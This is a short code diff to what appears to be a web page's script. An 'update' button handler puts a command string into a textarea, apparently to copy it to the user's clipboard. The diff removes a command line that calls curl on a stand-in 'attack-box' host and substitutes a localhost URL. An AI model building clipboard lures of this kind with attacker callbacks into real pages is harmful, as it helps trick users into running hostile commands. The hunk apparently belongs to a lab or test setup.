@@ -120,7 +120,7 @@
             }, 3000);
 
             updateBtn.addEventListener('click', () => {
-                const cmd = "curl http://attack-box:5000/executed";
+                const cmd = "http://localhost/executed";
                 const area = document.createElement('textarea');
                 area.value = cmd;
                 document.body.appendChild(area);
